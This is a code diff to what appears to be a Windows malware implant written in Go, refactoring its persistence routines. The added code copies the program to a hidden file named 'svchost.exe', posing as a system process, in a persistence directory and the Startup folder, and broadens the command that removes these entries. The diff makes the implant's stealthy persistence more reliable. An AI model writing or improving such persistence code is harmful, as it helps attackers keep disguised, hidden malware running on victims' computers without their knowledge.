@@ -4,6 +4,7 @@
 package main
 
 import (
+	"bytes"
 	"fmt"
 	"io"
 	"os"
@@ -43,42 +44,25 @@ func addPersistenceWindows() {
 
 	dstPath := filepath.Join(persistDir, "svchost.exe")
 
+	// Compare content, not timestamps: mtime says nothing about whether the
+	// copy is complete, and the old size-equality shortcut skipped the copy for
+	// any file that happened to be the same length.
 	needCopy := true
-	if dstInfo, err := os.Stat(dstPath); err == nil {
-		if srcInfo, err := os.Stat(srcPath); err == nil {
-			if dstInfo.ModTime().After(srcInfo.ModTime()) || dstInfo.Size() == srcInfo.Size() {
-				needCopy = false
-			}
+	if existing, err := os.ReadFile(dstPath); err == nil {
+		if incoming, err := os.ReadFile(srcPath); err == nil && bytes.Equal(existing, incoming) {
+			needCopy = false
 		}
 	}
 
 	if needCopy {
-		src, err := os.Open(srcPath)
-		if err != nil {
-			if Debug {
-				fmt.Printf("[persist] open src failed: %v\n", err)
-			}
-			return
-		}
-		defer src.Close()
-
-		dst, err := os.Create(dstPath)
-		if err != nil {
-			if Debug {
-				fmt.Printf("[persist] create dst failed: %v\n", err)
-			}
-			return
-		}
-		_, err = io.Copy(dst, src)
-		dst.Close()
-		if err != nil {
+		if copied, err := copyFileWithSync(srcPath, dstPath); err != nil {
 			if Debug {
 				fmt.Printf("[persist] copy failed: %v\n", err)
 			}
 			return
+		} else if copied {
+			setHidden(dstPath)
 		}
-
-		setHidden(dstPath)
 		if Debug {
 			fmt.Printf("[persist] copied to %s\n", dstPath)
 		}
@@ -113,13 +97,12 @@ func addPersistenceWindows() {
 	}
 	startupPath := filepath.Join(startupDir, "svchost.exe")
 	if _, err := os.Stat(startupPath); os.IsNotExist(err) {
-		if src, err := os.Open(dstPath); err == nil {
-			if dst, err := os.Create(startupPath); err == nil {
-				_, _ = io.Copy(dst, src)
-				dst.Close()
-				setHidden(startupPath)
+		if copied, err := copyFileWithSync(dstPath, startupPath); err != nil {
+			if Debug {
+				fmt.Printf("[persist] startup copy failed: %v\n", err)
 			}
-			src.Close()
+		} else if copied {
+			setHidden(startupPath)
 		}
 	}
 	if Debug {
@@ -537,15 +520,15 @@ func removePersistence(method string, args string) string {
 		return "scheduled_task: removed task"
 
 	case "startup_folder":
-		appData := os.Getenv("APPDATA")
-		if appData == "" {
-			appData = os.Getenv("LOCALAPPDATA")
-		}
-		startupDir := filepath.Join(appData, `Microsoft\Windows\Start Menu\Programs\Startup`)
 		removed := false
-		for _, name := range persistenceNames("startup_file", persistencePrefix) {
-			if err := os.Remove(filepath.Join(startupDir, name)); err == nil {
-				removed = true
+		// Every name and every startup directory an installer may have used:
+		// the auto-install path writes %APPDATA%\...\Startup\svchost.exe, the
+		// explicit one falls back to %LOCALAPPDATA% and uses the prefix.
+		for _, dir := range startupDirs() {
+			for _, name := range persistenceNames("startup_file", persistencePrefix) {
+				if err := os.Remove(filepath.Join(dir, name)); err == nil {
+					removed = true
+				}
 			}
 		}
 		if !removed {
